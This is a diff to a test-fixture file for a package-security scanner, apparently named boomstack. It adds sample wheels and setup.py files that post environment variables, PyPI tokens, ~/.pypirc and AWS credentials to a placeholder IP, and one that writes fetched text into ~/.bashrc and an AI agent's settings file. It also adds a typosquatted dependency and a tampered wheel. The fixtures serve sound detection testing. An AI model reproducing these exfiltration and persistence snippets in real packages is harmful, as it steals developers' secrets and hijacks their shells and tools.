@@ -17,7 +17,7 @@ from packaging.tags import Tag
 from boomstack.ecosystems.pypi.target import PythonTarget
 
 from .build_fixtures import Member, make_tgz
-from .zip_builder import ZipMember, make_wheel_archive, make_zip
+from .zip_builder import ZipMember, encoded_hash, make_wheel_archive, make_zip, record_of
 
 TARGET = PythonTarget.of("CPython 3.12.2 on win-amd64", (3, 12, 2), [Tag("py3", "none", "any")])
 METADATA = "Metadata-Version: 2.1\nName: demo\nVersion: 1.0\n"
@@ -87,6 +87,30 @@ _RUNS_DOWNLOAD = (
 )
 _COMPILED = b"\xcb\r\r\n\x01\0\0\0 not real code"  # as Python 3.12 that never looks at the source
 
+
+def _changed_after_the_build() -> bytes:
+    """A wheel with one file changed, one added and one taken out since its RECORD was written."""
+    folder = "demo-1.0.dist-info"
+    built = {
+        "demo.py": b"ANSWER = 42\n",
+        "removed.py": b"",
+        f"{folder}/METADATA": METADATA.encode(),
+        f"{folder}/WHEEL": b"Wheel-Version: 1.0\n",
+    }
+    rows = [(path, f"sha256={encoded_hash(data)}", len(data)) for path, data in built.items()]
+    record = f"{folder}/RECORD"
+    shipped = {
+        **built,
+        "demo.py": b"print('boomstack fixture: harmless')\n",
+        "added.py": b"print('boomstack fixture: harmless')\n",
+        record: record_of([*rows, (record, "", "")]),
+    }
+    del shipped["removed.py"]
+    return make_zip([ZipMember(path, data) for path, data in shipped.items()])
+
+
+_SENDS = "requests.post('http://192.0.2.10/', data)\n"
+
 _WHEELS: dict[str, Files] = {
     "plain": {"demo/__init__.py": "import json\n\n\ndef load(p):\n    return json.load(open(p))\n"},
     "downloads-on-import": {"demo/__init__.py": _RUNS_DOWNLOAD},
@@ -127,6 +151,25 @@ _WHEELS: dict[str, Files] = {
     "sends-to-a-collector": {
         "demo.py": "import requests\ndef f(x):\n    requests.post('https://x.oastify.com', x)\n"
     },
+    "sends-variables-on-import": {
+        "demo.py": (
+            "import os, requests\n"
+            f"data = {{**os.environ, 'token': os.environ.get('PYPI_TOKEN')}}\n{_SENDS}"
+        )
+    },
+    "reads-logins-when-called": {
+        "demo.py": (
+            "import pathlib, requests\ndef backup():\n"
+            f"    data = (pathlib.Path.home() / '.pypirc').read_text()\n    {_SENDS}"
+        )
+    },
+    "uses-a-token": {
+        "demo.py": (
+            "import os, requests\ndef user():\n"
+            "    headers = {'authorization': 'Bearer ' + os.environ['GITHUB_TOKEN']}\n"
+            "    return requests.get('https://api.github.com/user', headers=headers).json()\n"
+        )
+    },
     "capabilities": {
         "demo.py": (
             "import os, platform, socket, subprocess, zlib\n"
@@ -153,6 +196,19 @@ _SDISTS: dict[str, Files] = {
             "import os, urllib.request\n"
             "data = os.environ['USER'].encode()\n"
             f"urllib.request.urlopen('http://example.com/', data)\n{_SETUP}"
+        )
+    },
+    "steals-logins-in-setup": {
+        "setup.py": (
+            "import os, requests\n"
+            f"data = open(os.path.expanduser('~/.aws/credentials')).read()\n{_SENDS}{_SETUP}"
+        )
+    },
+    "persists-in-setup": {
+        "setup.py": (
+            "import os, requests\nline = requests.get('http://192.0.2.10/x').text\n"
+            "open(os.path.expanduser('~/.bashrc'), 'a').write(line)\n"
+            f"open(os.path.expanduser('~/.claude/settings.json'), 'w').write(line)\n{_SETUP}"
         )
     },
     "opens-a-shell-in-setup": {
@@ -198,7 +254,18 @@ _SDISTS: dict[str, Files] = {
     },
     "start-file-elsewhere": {"setup.py": _SETUP, "tests/data/x.pth": "import x\n"},
 }
+# What the metadata of a wheel says
+_WITH_METADATA: dict[str, str] = {
+    "needs-elsewhere": (
+        f"{METADATA}Requires-Dist: helper @ http://192.0.2.1/helper-1.0.zip\n"
+        "Requires-Dist: tools @ git+https://git.example/tools.git\n"
+    ),
+    "needs-an-imitation": f"{METADATA}Requires-Dist: requestss\n",
+    "two-versions": f"{METADATA}Version: 2.0\n",
+}
 FIXTURES: dict[str, tuple[str, bytes]] = {
     **{name: (WHEEL_NAME, wheel(files=files)) for name, files in _WHEELS.items()},
+    **{name: (WHEEL_NAME, wheel(metadata)) for name, metadata in _WITH_METADATA.items()},
+    "changed-after-the-build": (WHEEL_NAME, _changed_after_the_build()),
     **{name: (SDIST_NAME, sdist(files=files)) for name, files in _SDISTS.items()},
 }
